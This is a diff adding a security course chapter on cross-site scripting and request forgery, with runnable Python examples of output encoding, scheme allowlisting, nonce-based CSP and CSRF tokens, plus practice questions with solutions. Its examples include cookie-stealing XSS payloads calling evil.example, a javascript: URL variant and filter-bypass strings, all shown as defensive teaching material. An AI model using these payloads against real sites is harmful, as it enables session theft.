@@ -1,0 +1,298 @@
+---
+title: "Cross-site scripting and request forgery"
+summary: "Stored, reflected and DOM XSS, output encoding and Content Security Policy; CSRF and SameSite cookies."
+prerequisites: [cy-injection, cy-web-model]
+estimated_minutes: 150
+status: resources-verified
+---
+
+Two attacks exploit the way browsers trust websites. **Cross-site scripting** gets an attacker’s JavaScript running inside your site, where the same-origin policy no longer protects anyone. **Cross-site request forgery** gets a victim’s browser to send your site a request they never meant to make. By the end of this chapter you will recognise stored, reflected and DOM-based XSS, prevent it with output encoding that fits the context, add a strict Content Security Policy, and stop CSRF with SameSite cookies and tokens, all shown in small Python programs you can run.
+
+## Cross-site scripting
+
+**Cross-site scripting** (**XSS**) is injection, from <Ref to="cy-injection" />, into a web page: untrusted text is placed into HTML or JavaScript, and the browser runs part of it as code. Because that code runs **inside your origin**, it can do anything your own scripts can: read the page, make requests with the user’s session, change what the user sees (a fake login form, a changed bank account number) and, if the session cookie is not `HttpOnly`, steal it.
+
+Here Crumb & Co shows customer reviews. Version 1 pastes the review text into the HTML:
+
+```python
+import html
+
+review = '<script>fetch("https://evil.example/c?" + document.cookie)</script>'
+
+def render_review_v1(text):
+    return f'<p class="review">{text}</p>'                 # pastes the text in as HTML
+
+def render_review(text):
+    return f'<p class="review">{html.escape(text)}</p>'    # encodes it as text
+
+print(render_review_v1(review))
+print(render_review(review))
+```
+
+```text
+<p class="review"><script>fetch("https://evil.example/c?" + document.cookie)</script></p>
+<p class="review">&lt;script&gt;fetch(&quot;https://evil.example/c?&quot; + document.cookie)&lt;/script&gt;</p>
+```
+
+In version 1 the review is a working `<script>` element: every visitor’s browser would run it and send their cookies to `evil.example`. `html.escape` replaces the characters HTML gives meaning to, `<`, `>`, `&` and quotes, with **HTML entities** such as `&lt;`, which the browser displays as the characters but never treats as markup. This is **output encoding**, and it is the main defence: the review shows exactly as typed, harmlessly.
+
+## Three kinds of XSS
+
+- **Stored XSS**: the payload is saved by the site (a review, a profile name, a support ticket) and served to everyone who views it. The most dangerous, because victims only have to visit a normal page, and it can reach staff using an admin panel.
+- **Reflected XSS**: the payload is in the request, typically a link’s query string such as a search term, and the page reflects it straight back. The attacker must get the victim to open a crafted link, by email or message.
+- **DOM-based XSS**: the server is not involved at all; the page’s own JavaScript takes something from the address or another source and writes it into the page unsafely, for example `element.innerHTML = location.hash`. The fix is in the front-end code: use `textContent`, which always treats text as text, instead of `innerHTML`.
+
+```js
+// DOM XSS: whatever follows # in the address becomes HTML
+document.getElementById("greeting").innerHTML = decodeURIComponent(location.hash.slice(1));
+
+// Safe: always shown as text
+document.getElementById("greeting").textContent = decodeURIComponent(location.hash.slice(1));
+```
+
+`location.hash` is the part of the address after `#`, and `slice(1)` drops the `#` itself. Juice Shop has challenges for all three kinds: try its DOM XSS challenge in your lab’s search box once you have read this chapter.
+
+## Encoding must match the context
+
+Where the untrusted text lands decides what “safe” means:
+
+| Where the text goes | What to do |
+|---|---|
+| Between HTML tags | HTML-encode it |
+| Inside an attribute | HTML-encode, and always quote the attribute |
+| In a URL (`href`, `src`) | Allow only `http`/`https`, then encode |
+| Inside a `<script>` block | Avoid; pass data as JSON in a data attribute |
+| In CSS | Avoid |
+
+The URL row needs care, because encoding alone is not enough:
+
+```python
+from urllib.parse import urlsplit
+
+def profile_link_v1(url):
+    return f'<a href="{html.escape(url)}">my website</a>'
+
+def profile_link(url):
+    if urlsplit(url).scheme not in ("http", "https"):
+        url = "#"                                         # refuse javascript:, data: and the rest
+    return f'<a href="{html.escape(url)}">my website</a>'
+
+attack = "javascript:fetch('https://evil.example/c?'+document.cookie)"
+print(profile_link_v1(attack))
+print(profile_link(attack))
+print(profile_link("https://ama.example/bakes"))
+```
+
+```text
+<a href="javascript:fetch(&#x27;https://evil.example/c?&#x27;+document.cookie)">my website</a>
+<a href="#">my website</a>
+<a href="https://ama.example/bakes">my website</a>
+```
+
+Run it after the previous program. Version 1 encoded the URL correctly for an attribute, yet clicking the link still runs the attacker’s code, because a `javascript:` URL **is** code, and no special characters are needed. The fix checks the **scheme** against an allowlist before encoding.
+
+In practice, do not encode by hand. Modern **template engines** (Jinja2, Django templates) and front-end frameworks (React, Vue, Angular) encode by default in the right context. XSS creeps back in through their escape hatches, which all have alarming names: `|safe` and `Markup` in Jinja2, `dangerouslySetInnerHTML` in React, `v-html` in Vue, `bypassSecurityTrust…` in Angular. Search your code for them. If users must be able to write some HTML, such as bold text in a review, pass it through a dedicated **HTML sanitiser** library (DOMPurify in the browser, for example) that keeps only an allowlist of harmless tags.
+
+## Content Security Policy
+
+Output encoding stops XSS; a **Content Security Policy** (**CSP**), from <Ref to="cy-web-model" />, limits the damage when encoding is missed somewhere. A **strict CSP** allows only scripts carrying a random **nonce** (“number used once”) that the server puts in the header and in its own `<script>` tags. An injected script does not know this page’s nonce, so the browser refuses to run it:
+
+```python
+import secrets
+
+def csp_header():
+    nonce = secrets.token_urlsafe(16)          # new for every page served
+    policy = (f"script-src 'nonce-{nonce}' 'strict-dynamic'; "
+              "object-src 'none'; base-uri 'none'; frame-ancestors 'self'")
+    return nonce, policy
+
+nonce, policy = csp_header()
+print(policy.replace(nonce, "<random>"))
+print(f'<script nonce="{nonce}" src="/app.js"></script>'.replace(nonce, "<random>"))
+```
+
+```text
+script-src 'nonce-<random>' 'strict-dynamic'; object-src 'none'; base-uri 'none'; frame-ancestors 'self'
+<script nonce="<random>" src="/app.js"></script>
+```
+
+The program replaces the random nonce with `<random>` before printing, so you see the same output every time. `'strict-dynamic'` lets scripts the trusted script loads run too; `object-src 'none'` blocks old plug-ins; `base-uri 'none'` stops an injected `<base>` tag redirecting relative script paths; `frame-ancestors 'self'` prevents clickjacking. A strict CSP also blocks inline event handlers such as `onclick="…"` and `javascript:` URLs, so pages may need small changes. Roll it out with `Content-Security-Policy-Report-Only` first, which reports what would be blocked without blocking it.
+
+## Cross-site request forgery
+
+You saw in <Ref to="cy-web-model" /> that the same-origin policy stops other sites **reading** your responses, but not **sending** requests. **Cross-site request forgery** (**CSRF**) abuses that: a page on `evil.example` contains a hidden form that posts to `crumbandco.example/account/email`, submitted automatically by a script. If the victim is logged in and the browser attaches their session cookie, Crumb & Co sees a genuine-looking request to change their email to the attacker’s, and then the attacker resets the password. The attacker never sees a response; they do not need to.
+
+The first defence is the cookie’s **SameSite** attribute. Here is a simplified model of how browsers decide:
+
+```python
+import hmac
+
+def browser_sends_cookie(samesite, cross_site, method, top_level):
+    # A simplified model of what browsers do with a session cookie.
+    if not cross_site or samesite == "None":
+        return True
+    if samesite == "Lax":
+        return method == "GET" and top_level    # only plain link-following
+    return False                               # Strict
+
+# A hidden form on evil.example that posts to Crumb & Co's change-email page:
+for samesite in ["None", "Lax", "Strict"]:
+    sent = browser_sends_cookie(samesite, cross_site=True, method="POST", top_level=True)
+    print(f"SameSite={samesite:6} forged POST carries the session cookie: {sent}")
+```
+
+```text
+SameSite=None   forged POST carries the session cookie: True
+SameSite=Lax    forged POST carries the session cookie: False
+SameSite=Strict forged POST carries the session cookie: False
+```
+
+`Lax`, the default in modern browsers, still sends the cookie when a user follows a normal link from another site (a top-level `GET`), so that arriving from a search engine keeps you logged in, but not on a cross-site `POST`. That is why **state-changing actions must never use `GET`**: a link or image on another site could trigger them.
+
+SameSite is strong, but not complete: older browsers, `SameSite=None` cookies needed for some integrations, and “same-site” requests from a compromised subdomain are not covered. So important forms also carry a **CSRF token**: a random value tied to the session, included in each form, and checked by the server. Another site cannot read the token (the same-origin policy again), so it cannot include it.
+
+```python
+sessions = {"k7Qx92fLp3": {"user": "ama", "csrf": secrets.token_urlsafe(32)}}
+
+def change_email(session_id, form):
+    session = sessions.get(session_id)
+    if session is None:
+        return "401 please log in"
+    if not hmac.compare_digest(form.get("csrf", ""), session["csrf"]):
+        return "403 missing or wrong CSRF token"
+    return f"200 email for {session['user']} changed to {form['email']}"
+
+real_form = {"email": "ama@new.example", "csrf": sessions["k7Qx92fLp3"]["csrf"]}
+forged_form = {"email": "attacker@evil.example"}     # evil.example cannot read the token
+print(change_email("k7Qx92fLp3", real_form))
+print(change_email("k7Qx92fLp3", forged_form))
+```
+
+```text
+200 email for ama changed to ama@new.example
+403 missing or wrong CSRF token
+```
+
+Run it after the previous programs. `hmac.compare_digest` compares in constant time, as in <Ref to="cy-hashing" />. Web frameworks have this built in (Django’s CSRF middleware, Flask-WTF, Rails’ authenticity tokens): switch it on rather than writing your own. APIs that authenticate with a token in an `Authorization` header instead of a cookie are not open to CSRF, because browsers never add that header automatically. Re-asking for the password or MFA before especially sensitive changes, like the email or payout account, adds a final layer.
+
+<Walkthrough name="cy-xss-csrf-flows" />
+
+Notice the connection: **XSS defeats CSRF defences**. A script running in your origin can read the CSRF token and send any request it likes. Fix XSS first.
+
+## Common mistakes
+
+- **Building HTML with string concatenation** instead of an auto-escaping template engine.
+- **Using escape hatches** (`|safe`, `dangerouslySetInnerHTML`, `v-html`, `innerHTML`) on user data.
+- **Encoding for the wrong context**, such as trusting HTML encoding inside a `href` or a `<script>` block.
+- **Filtering out `<script>`** instead of encoding. There are countless other ways to run code: event handlers, `javascript:` URLs, SVG.
+- **No CSP**, or a CSP with `'unsafe-inline'`, which lets injected inline scripts run.
+- **Changing state on `GET` requests.**
+- **Relying on SameSite alone** for important actions, or turning off the framework’s CSRF protection to make an error go away.
+
+## Practice
+
+**1. (warm-up)** Why is XSS so damaging compared with an attack from another website?
+
+<Solution>
+
+The attacker’s script runs **inside your origin**, so the same-origin policy no longer protects anything: it can read the page, act with the user’s session and change what they see.
+
+</Solution>
+
+**2. (warm-up)** Which kind of XSS is a malicious review shown to every visitor?
+
+<Solution>
+
+**Stored XSS**: the payload is saved by the site and served to everyone who views the page.
+
+</Solution>
+
+**3. (warm-up)** What does `html.escape("<b>")` return, and how does a browser show it?
+
+<Solution>
+
+`&lt;b&gt;`. The browser displays the characters `<b>` as text, not as a bold tag.
+
+</Solution>
+
+**4. (standard)** A search page prints “No results for *[search term]*” using the term from the URL, without encoding. What kind of XSS is this, and how would an attacker use it?
+
+<Solution>
+
+**Reflected XSS**. The attacker crafts a link whose search term contains a script, and gets the victim to open it (by email or a message). The page reflects the script back and the victim’s browser runs it in the site’s origin.
+
+</Solution>
+
+**5. (standard)** Use `profile_link` on `"JAVASCRIPT:alert(1)"` with capital letters. Is it refused? Why?
+
+<Solution>
+
+```python
+print(profile_link("JAVASCRIPT:alert(1)"))
+```
+
+```text
+<a href="#">my website</a>
+```
+
+Run it after the link program. Yes: `urlsplit` returns the scheme in lower case, so `javascript` is not in the allowlist. Checking against an allowlist (rather than blocking the word “javascript”) is what makes this robust.
+
+</Solution>
+
+**6. (standard)** A developer blocks XSS by removing the text `<script>` from all input. Give two reasons this fails.
+
+<Solution>
+
+(1) Many payloads need no `<script>` tag: event handlers such as `<img src=x onerror=…>`, `javascript:` URLs, SVG. (2) Filters can be bypassed, for example `<scr<script>ipt>`, which becomes `<script>` once the inner part is removed. Encode output for its context instead.
+
+</Solution>
+
+**7. (standard)** How does a nonce-based CSP stop an injected `<script>` from running?
+
+<Solution>
+
+The policy allows only scripts carrying this page’s random **nonce**, which is new for every response. The attacker’s injected script, written in advance, cannot know it, so the browser refuses to run it.
+
+</Solution>
+
+**8. (standard)** Why must actions like “delete my account” never be triggered by a `GET` request?
+
+<Solution>
+
+`SameSite=Lax` cookies are still sent on top-level cross-site `GET` navigations, and `GET` requests are also made by links, images and prefetching. Another site could trigger the action just by getting the victim to load a URL. State-changing actions should use `POST` (or `PUT`/`DELETE`) with CSRF protection.
+
+</Solution>
+
+**9. (standard)** Why can’t the attacker’s page simply read the CSRF token from Crumb & Co’s form and include it?
+
+<Solution>
+
+Reading Crumb & Co’s page from `evil.example` is blocked by the **same-origin policy**. The token is only visible to pages from Crumb & Co’s own origin, unless an XSS flaw puts the attacker’s code there.
+
+</Solution>
+
+**10. (stretch)** An API uses a JSON Web Token sent in the `Authorization` header, not cookies. Does it need CSRF tokens? What about XSS?
+
+<Solution>
+
+It does not need CSRF tokens: browsers never attach `Authorization` headers to cross-site requests automatically, so a forged request carries no credentials. But XSS matters even more: a token stored where JavaScript can read it (such as `localStorage`) can be stolen by any injected script.
+
+</Solution>
+
+<Exercises />
+
+## Summary
+
+- **XSS** is injection into web pages; the attacker’s code runs in your origin. **Stored**, **reflected** and **DOM-based** XSS differ in where the payload comes from.
+- Prevent it with **output encoding** for the right context, ideally by auto-escaping **template engines** and frameworks; allowlist URL schemes; avoid escape hatches; sanitise any HTML you must allow.
+- A strict **CSP** with a **nonce** limits the damage if encoding is missed.
+- **CSRF** makes a victim’s browser send forged requests with their cookies. Stop it with **SameSite** cookies, **CSRF tokens**, no state changes on `GET`, and re-authentication for sensitive changes.
+- XSS defeats CSRF protection, so fix XSS first.
+
+## Go deeper
+
+- [Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html), OWASP. Output encoding for each context, frameworks, sanitising and CSP.
+- [Cross-Site Request Forgery Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html), OWASP. Synchronizer tokens, signed double-submit cookies, SameSite and more.
+- [Mitigate cross-site scripting with a strict Content Security Policy](https://web.dev/articles/strict-csp), web.dev. How nonce- and hash-based strict CSPs work and how to roll one out.
+- [Content Security Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP), MDN Web Docs. Every CSP directive explained.
+- [Cross-site scripting](https://portswigger.net/web-security/cross-site-scripting), PortSwigger Web Security Academy. Reflected, stored and DOM XSS, with free practice labs built to be attacked.
